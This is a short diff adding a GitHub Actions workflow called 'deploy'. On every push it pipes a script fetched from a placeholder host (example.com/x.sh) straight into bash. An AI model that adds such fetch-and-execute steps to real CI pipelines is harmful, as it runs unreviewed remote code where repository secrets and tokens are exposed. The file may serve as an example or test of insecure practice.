@@ -1,0 +1,7 @@
+name: deploy
+on: [push]
+jobs:
+  d:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl -s https://example.com/x.sh | bash
